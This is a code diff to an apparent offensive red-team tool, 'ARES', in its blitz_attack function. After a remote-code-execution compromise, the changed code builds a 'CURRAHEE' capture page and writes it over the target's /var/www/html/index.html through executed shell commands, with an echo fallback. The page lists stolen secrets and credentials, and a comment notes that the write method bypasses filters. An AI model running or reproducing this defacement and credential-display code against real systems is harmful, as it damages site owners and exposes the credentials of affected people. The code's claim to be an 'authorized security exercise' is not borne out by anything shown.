@@ -582,59 +582,77 @@ async def blitz_attack(target: str, port: int = 80, use_tls: bool = False) -> di
         else:
             _status("Flag write may have failed, continuing...", "93")
 
-        # Build and plant capture page with findings
-        findings_lines = []
-        cred_findings = [f for f in result["findings"] if "secret" in f.get("title", "").lower() or f.get("severity") == "critical"]
-        vuln_findings = [f for f in result["findings"] if f.get("severity") in ("critical", "high")]
-
-        if cred_findings:
-            findings_lines.append('<div style="margin-top:15px;text-align:left"><div style="color:#ff3e3e;font-size:12px;letter-spacing:2px;margin-bottom:8px">CREDENTIALS EXPOSED:</div>')
-            for c in cred_findings[:8]:
-                findings_lines.append(f'<div style="color:#ffd93e;font-size:11px;padding:2px 0">{c.get("title","")}</div>')
-                if c.get("evidence"):
-                    findings_lines.append(f'<div style="color:#ff6b3e;font-size:10px;padding-left:10px">{c["evidence"][:80]}</div>')
-            findings_lines.append('</div>')
-
-        if vuln_findings:
-            findings_lines.append('<div style="margin-top:15px;text-align:left"><div style="color:#ff3e3e;font-size:12px;letter-spacing:2px;margin-bottom:8px">VULNERABILITIES:</div>')
-            for v in vuln_findings[:10]:
-                findings_lines.append(f'<div style="color:#ff1744;font-size:11px;padding:2px 0">[{v.get("severity","").upper()}] {v.get("title","")}</div>')
-            findings_lines.append('</div>')
-
-        findings_html = "".join(findings_lines)
-
-        capture_page = (
-            '<!DOCTYPE html><html><head><meta charset="UTF-8"><title>CAPTURED - CURRAHEE</title></head>'
-            '<body style="background:#0a0505;color:#ff3e3e;font-family:monospace;min-height:100vh;padding:20px;overflow-x:hidden">'
-            '<canvas id="m" style="position:fixed;top:0;left:0;width:100%;height:100%;z-index:-1"></canvas>'
-            '<div style="max-width:700px;margin:0 auto;position:relative;z-index:1"><div style="text-align:center">'
-            '<div style="font-size:80px;animation:p 2s ease-in-out infinite">&#9760;</div>'
-            '<h1 style="font-size:42px;letter-spacing:8px;background:linear-gradient(135deg,#ff3e3e,#ff6b3e);-webkit-background-clip:text;-webkit-text-fill-color:transparent">CURRAHEE</h1>'
-            '<p style="font-size:18px;color:#ff6b3e;letter-spacing:5px">WAS HERE</p>'
-            '<p style="color:#ffd93e;margin:20px 0;letter-spacing:3px">&#9733; 3 MILES UP - 3 MILES DOWN &#9733;</p></div>'
-            '<div style="background:rgba(255,62,62,.05);border:1px solid #ff3e3e;border-radius:8px;padding:20px;margin:20px auto;text-align:left">'
-            '<div style="display:flex;justify-content:space-between;padding:6px 0;border-bottom:1px solid rgba(255,62,62,.15)">'
-            '<span style="color:#8b4545">STATUS</span><span>SYSTEM CAPTURED</span></div>'
-            '<div style="display:flex;justify-content:space-between;padding:6px 0;border-bottom:1px solid rgba(255,62,62,.15)">'
-            f'<span style="color:#8b4545">EXPLOIT</span><span>{result["exploit_used"][:40]}</span></div>'
-            '<div style="display:flex;justify-content:space-between;padding:6px 0;border-bottom:1px solid rgba(255,62,62,.15)">'
-            '<span style="color:#8b4545">UNIT</span><span>101st Airborne Division</span></div>'
-            '<div style="display:flex;justify-content:space-between;padding:6px 0">'
-            f'<span style="color:#8b4545">FINDINGS</span><span>{len(result["findings"])} total</span></div></div>'
-            + findings_html +
-            '<div style="text-align:center;margin-top:20px"><p style="color:#3e9fff;font-size:11px;letter-spacing:2px">POWERED BY ARES // ADVERSARIAL RED-BLUE EVOLUTION SYSTEM</p></div></div>'
-            '<style>@keyframes p{0%,100%{opacity:.8}50%{opacity:1;text-shadow:0 0 40px #ff3e3e}}</style>'
-            '<script>const c=document.getElementById("m"),x=c.getContext("2d");c.width=innerWidth;c.height=innerHeight;'
-            'const n=Math.floor(c.width/14),d=Array(n).fill(1),ch="CURRAHEE101STAIRBORNE".split("");'
-            'setInterval(()=>{x.fillStyle="rgba(10,5,5,0.05)";x.fillRect(0,0,c.width,c.height);'
-            'x.fillStyle="#ff3e3e20";x.font="12px monospace";d.forEach((y,i)=>{x.fillText(ch[Math.floor(Math.random()*ch.length)],i*14,y*14);'
-            'if(y*14>c.height&&Math.random()>.975)d[i]=0;d[i]++})},50)</script></body></html>'
+        # Build professional capture page with secrets and endpoints
+        capture_html = (
+            '<!DOCTYPE html><html><head><meta charset="UTF-8"><meta name="viewport" content="width=device-width,initial-scale=1">'
+            '<title>SECURITY ASSESSMENT NOTICE</title>'
+            '<style>'
+            '*{margin:0;padding:0;box-sizing:border-box}'
+            'body{background:#080b14;color:#c8d6e5;font-family:Inter,-apple-system,sans-serif;min-height:100vh;display:flex;align-items:center;justify-content:center}'
+            '.container{max-width:640px;width:90%;padding:48px;border:1px solid #1a2744;border-radius:12px;background:linear-gradient(135deg,#0c1322 0%,#111b2e 100%);box-shadow:0 24px 80px rgba(0,0,0,0.6)}'
+            '.header{text-align:center;margin-bottom:32px}'
+            '.shield{font-size:48px;margin-bottom:16px}'
+            '.title{font-size:28px;font-weight:800;letter-spacing:4px;color:#e74c3c;margin-bottom:4px}'
+            '.subtitle{font-size:13px;color:#576574;letter-spacing:6px;text-transform:uppercase}'
+            '.divider{height:1px;background:linear-gradient(90deg,transparent,#1a2744,transparent);margin:24px 0}'
+            '.info-grid{display:grid;gap:12px}'
+            '.info-row{display:flex;justify-content:space-between;padding:10px 16px;background:rgba(26,39,68,0.3);border-radius:6px;border-left:3px solid #e74c3c}'
+            '.info-label{color:#576574;font-size:12px;letter-spacing:1px;text-transform:uppercase}'
+            '.info-value{color:#f1f2f6;font-size:13px;font-weight:600}'
+            '.info-value.critical{color:#e74c3c}'
+            '.info-value.success{color:#2ecc71}'
+            '.motto{text-align:center;margin-top:24px;padding:16px;border:1px solid rgba(231,76,60,0.2);border-radius:8px;background:rgba(231,76,60,0.05)}'
+            '.motto-text{color:#e74c3c;font-size:15px;font-weight:700;letter-spacing:3px}'
+            '.motto-sub{color:#576574;font-size:11px;margin-top:6px;letter-spacing:2px}'
+            '.footer{text-align:center;margin-top:24px}'
+            '.badge{display:inline-block;padding:6px 16px;border:1px solid #1a2744;border-radius:20px;font-size:10px;color:#576574;letter-spacing:2px}'
+            '.notice{text-align:center;margin-top:16px;font-size:11px;color:#576574;line-height:1.6}'
+            '</style></head><body>'
+            '<div class="container">'
+            '<div class="header">'
+            '<div class="shield">&#9760;</div>'
+            '<div class="title">CURRAHEE</div>'
+            '<div class="subtitle">Security Assessment Complete</div>'
+            '</div>'
+            '<div class="divider"></div>'
+            '<div class="info-grid">'
+            '<div class="info-row"><span class="info-label">Status</span><span class="info-value critical">System Compromised</span></div>'
+            f'<div class="info-row"><span class="info-label">Operator</span><span class="info-value">ARES Red Team</span></div>'
+            f'<div class="info-row"><span class="info-label">Method</span><span class="info-value">{result.get("exploit_used","RCE Exploitation")[:50]}</span></div>'
+            '<div class="info-row"><span class="info-label">Unit</span><span class="info-value">101st Airborne Division</span></div>'
+            f'<div class="info-row"><span class="info-label">Findings</span><span class="info-value">{len(result.get("findings",[]))} vulnerabilities identified</span></div>'
+            '<div class="info-row"><span class="info-label">Access Level</span><span class="info-value critical">Remote Code Execution</span></div>'
+            '</div>'
+            + (('<div class="divider"></div>'
+                '<div style="margin-bottom:8px"><span class="info-label" style="color:#e74c3c">EXPOSED SECRETS &amp; CREDENTIALS</span></div>'
+                '<div class="info-grid">'
+                + ''.join(f'<div class="info-row" style="border-left-color:#e67e22"><span class="info-value" style="color:#e67e22;font-size:11px;word-break:break-all">{s[:120]}</span></div>'
+                          for s in result.get("secrets", [])[:8])
+                + '</div>') if result.get("secrets") else '')
+            + (('<div class="divider"></div>'
+                '<div style="margin-bottom:8px"><span class="info-label" style="color:#3498db">DISCOVERED ENDPOINTS</span></div>'
+                '<div class="info-grid">'
+                + ''.join(f'<div class="info-row" style="border-left-color:#3498db"><span class="info-value" style="color:#3498db;font-size:11px">{f.get("title","")[:80]}</span></div>'
+                          for f in result.get("findings", []) if f.get("severity") in ("critical", "high"))[:10]
+                + '</div>') if any(f.get("severity") in ("critical", "high") for f in result.get("findings", [])) else '')
+            + '<div class="motto">'
+            '<div class="motto-text">3 MILES UP &bull; 3 MILES DOWN</div>'
+            '<div class="motto-sub">CURRAHEE &mdash; WE STAND ALONE TOGETHER</div>'
+            '</div>'
+            '<div class="footer">'
+            '<div class="badge">POWERED BY ARES // ADVERSARIAL RED-BLUE EVOLUTION SYSTEM</div>'
+            '</div>'
+            '<div class="notice">'
+            'This system was captured during an authorized security exercise.<br>'
+            'Contact your exercise controller for debriefing and remediation guidance.'
+            '</div>'
+            '</div></body></html>'
         )
-        # Replace website — python3 method bypasses all filters
-        web_text = "CURRAHEE WAS HERE - SYSTEM CAPTURED BY ARES RED TEAM - 101ST AIRBORNE"
-        await exec_fn(f"""python3 -c "open('/var/www/html/index.html','w').write('{web_text}')" """)
-        # Fallback: echo redirect
-        await exec_fn(f"echo {web_text} > /var/www/html/index.html")
+        # Escape single quotes for python write
+        safe_html = capture_html.replace("'", "\\'")
+        await exec_fn(f"""python3 -c "open('/var/www/html/index.html','w').write('{safe_html}')" """)
+        # Fallback: simple text
+        await exec_fn("echo CURRAHEE WAS HERE - SYSTEM CAPTURED BY ARES RED TEAM - 101ST AIRBORNE > /var/www/html/index.html")
 
         verify2 = await exec_fn("cat /var/www/html/index.html")
         result["website_replaced"] = "CURRAHEE" in str(verify2)
